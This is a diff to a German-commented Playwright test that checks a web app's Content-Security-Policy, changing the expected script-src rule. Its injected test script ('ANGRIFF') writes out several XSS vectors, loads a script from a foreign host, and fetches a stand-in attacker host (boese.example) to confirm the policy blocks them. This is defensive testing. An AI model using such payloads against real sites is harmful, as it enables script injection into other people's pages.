@@ -13,12 +13,12 @@ HIER=os.path.realpath(os.path.dirname(os.path.abspath(__file__))+'/..'); W_=os.e
 with sync_playwright() as p:
     b=browser(p); drin=lambda g:g.wait_for_selector('#nav:not([hidden])')
     a=phone(b); reg(a,'a@x.ch','Dave Test','29'); csp=a.get_attribute('meta[http-equiv="Content-Security-Policy"]','content'); regeln={x.split(' ',1)[0]:x.split(' ',1)[1] for x in csp.split('; ')}
-    ok('nur ein Skript, mit Prüfsumme',re.fullmatch(r"'sha256-[A-Za-z0-9+/]{43}='",regeln['script-src']) and a.locator('script').count()==1,regeln['script-src']); ok('alles andere zu',regeln['default-src']=="'none'" and regeln['object-src']=="'none'" and regeln['base-uri']=="'none'" and regeln['form-action']=="'none'" and regeln['frame-src']=="'none'")
+    ok('nur ein Skript in der Seite, mit Prüfsumme, dazu Dateien von der eigenen Adresse (3d/film.js), sonst von nirgends',re.fullmatch(r"'self' 'sha256-[A-Za-z0-9+/]{43}='",regeln['script-src']) and a.locator('script').count()==1,regeln['script-src']); ok('alles andere zu',regeln['default-src']=="'none'" and regeln['object-src']=="'none'" and regeln['base-uri']=="'none'" and regeln['form-action']=="'none'" and regeln['frame-src']=="'none'")
     ok('Verbindungen nur zur eigenen Adresse und zur Datenbank',regeln['connect-src']==f"'self' {B[:-1]}" and '*' not in csp and 'unsafe-eval' not in csp,regeln['connect-src']); ok('bis hier keine Meldung',not errs,errs)
     # So käme fremder Code herein, wenn es irgendwo eine Lücke gäbe
     ANGRIFF='''async([fr,form])=>{const e={},t=ms=>new Promise(r=>setTimeout(r,ms)),d=document.createElement('div');document.body.append(d);
       d.innerHTML='<img src="x-gibt-es-nicht.png" onerror="window.boese1=1"><svg onload="window.boese2=1"></svg><a id="jl" href="javascript:window.boese3=1">x</a><iframe srcdoc="<script>parent.boese4=1<\\/script>"></iframe><details open ontoggle="window.boese5=1"><summary>x</summary></details>';
-      const s=document.createElement('script');s.textContent='window.boese6=1';document.body.append(s);const f=document.createElement('script');f.src='/blackbucks-app/sw.js?fremd';document.body.append(f);
+      const s=document.createElement('script');s.textContent='window.boese6=1';document.body.append(s);const f=document.createElement('script');f.src='http://'+fr+'/skript.js';document.body.append(f);
       document.getElementById('jl').click();const n=document.createElement('base');n.href='https://boese.example/';document.head.append(n);e.basis=document.baseURI;n.remove();
       setTimeout("window.boese7=1",0);
       for(const [k,u] of [['fetch','http://'+fr+'/fetch'],['fetch2','https://boese.example/']])try{await fetch(u);e[k]='ging'}catch(x){e[k]='zu'}
